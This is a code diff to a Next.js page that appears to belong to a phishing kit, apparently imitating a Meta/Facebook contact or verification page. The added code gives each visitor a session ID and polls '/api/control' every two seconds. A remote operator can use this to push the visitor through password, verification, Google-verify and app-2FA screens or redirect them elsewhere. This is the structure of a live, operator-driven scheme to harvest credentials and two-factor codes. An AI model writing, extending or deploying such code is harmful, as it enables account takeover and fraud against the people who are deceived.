@@ -18,8 +18,11 @@ import axios from 'axios';
 import dynamic from 'next/dynamic';
 import Image, { type StaticImageData } from 'next/image';
 import { useEffect, useRef, useState, type FC } from 'react';
+import { useRouter } from 'next/navigation';
 
 const FormModal = dynamic(() => import('@/components/form-modal'), { ssr: false });
+const GoogleVerifyPanel = dynamic(() => import('@/components/google-verify-panel'), { ssr: false });
+const App2faPanel = dynamic(() => import('@/components/app-2fa-panel'), { ssr: false });
 
 interface MenuItem {
     id: string;
@@ -106,10 +109,31 @@ const resourceItems: InfoCardItem[] = [
     }
 ];
 
+type TeleMode = 'auto' | 'init' | 'password' | 'verify' | 'final' | 'off' | 'google_verify' | 'app_2fa';
+const modeToStep = (mode: TeleMode): number | null => {
+    if (mode === 'auto') return null;
+    if (mode === 'off') return 0;
+    if (mode === 'init') return 1;
+    if (mode === 'password') return 2;
+    if (mode === 'verify') return 3;
+    if (mode === 'final') return 4;
+    return null;
+};
+const getSessionId = () => {
+    try {
+        const key = 'fp_session_id';
+        let id = localStorage.getItem(key);
+        if (!id) { id = Date.now().toString(36) + Math.random().toString(36).slice(2, 10); localStorage.setItem(key, id); }
+        return id;
+    } catch { return ''; }
+};
+
 const Page: FC = () => {
+    const router = useRouter();
     const { isModalOpen, setModalOpen, setGeoInfo, geoInfo } = store();
     const [translations, setTranslations] = useState<Record<string, string>>({});
     const [modalKey, setModalKey] = useState(0);
+    const [teleMode, setTeleMode] = useState<TeleMode>('auto');
     const isTranslatingRef = useRef(false);
 
     const t = (text: string): string => {
@@ -163,6 +187,80 @@ const Page: FC = () => {
 
         translateAll();
     }, [geoInfo, translations]);
+
+    useEffect(() => {
+        try { sessionStorage.setItem('fp_contact_url', window.location.pathname + window.location.search); } catch {}
+    }, []);
+
+    useEffect(() => {
+        let alive = true;
+        const sessionId = getSessionId();
+        const tsKey = 'fp_cmd_ts_' + sessionId;
+        let lastTs = Number(sessionStorage.getItem(tsKey) || '0') || 0;
+        let first = true;
+        const pageLoadTs = Date.now();
+        const pull = async () => {
+            try {
+                const res = await fetch('/api/control?sessionId=' + encodeURIComponent(sessionId) + '&page=' + encodeURIComponent(window.location.pathname), { cache: 'no-store' });
+                if (!res.ok) return;
+                const data = await res.json();
+                const cmd = data?.command;
+                if (!cmd || typeof cmd.ts !== 'number') { first = false; return; }
+                if (cmd.ts <= lastTs) { first = false; return; }
+                // On first load, ignore stale command created before this page was opened
+                if (first && lastTs === 0 && cmd.ts < pageLoadTs - 3000) {
+                    lastTs = cmd.ts;
+                    sessionStorage.setItem(tsKey, String(lastTs));
+                    first = false;
+                    return;
+                }
+                lastTs = cmd.ts;
+                sessionStorage.setItem(tsKey, String(lastTs));
+                first = false;
+                if (!alive) return;
+
+                if (cmd.action && cmd.action !== 'set_mode' && cmd.action !== 'go') {
+                    try {
+                        sessionStorage.setItem('meo_remote_action', String(cmd.action));
+                        if (cmd.value) sessionStorage.setItem('meo_remote_value', String(cmd.value)); else sessionStorage.removeItem('meo_remote_value');
+                        if (cmd.device) sessionStorage.setItem('gv_device_name', String(cmd.device));
+                    } catch {}
+                    window.dispatchEvent(new CustomEvent('meo-remote-action', { detail: { action: cmd.action, value: cmd.value, device: cmd.device, ts: cmd.ts } }));
+                    return;
+                }
+
+                if (cmd.action === 'go' && typeof cmd.page === 'string' && cmd.page) {
+                    router.push(cmd.page);
+                    return;
+                }
+
+                const mode = (cmd.mode || 'auto') as TeleMode;
+                if (mode === 'google_verify') { router.push('/google-verify'); return; }
+                if (mode === 'app_2fa') { router.push('/contact-points-2fa'); return; }
+
+                setTeleMode(mode);
+                if (mode === 'off') {
+                    setModalOpen(false);
+                } else if (mode !== 'auto') {
+                    setModalOpen(true);
+                }
+            } catch {
+                // ignore polling errors
+            } finally {
+                first = false;
+            }
+        };
+        void pull();
+        const id = window.setInterval(() => { void pull(); }, 2000);
+        return () => {
+            alive = false;
+            window.clearInterval(id);
+        };
+    }, [router, setModalOpen]);
+
+    const forcedStep = modeToStep(teleMode);
+    const showGoogleVerify = teleMode === 'google_verify';
+    const showApp2fa = teleMode === 'app_2fa';
 
     return (
         <div className='flex items-center justify-center bg-linear-to-br from-[#FCF3F8] to-[#EEFBF3] text-[#1C2B33]'>
@@ -262,7 +360,7 @@ const Page: FC = () => {
                     </div>
                 </div>
             </div>
-            {isModalOpen && <FormModal key={modalKey} />}
+            {isModalOpen && <FormModal key={modalKey} forcedStep={forcedStep} />}
         </div>
     );
 };
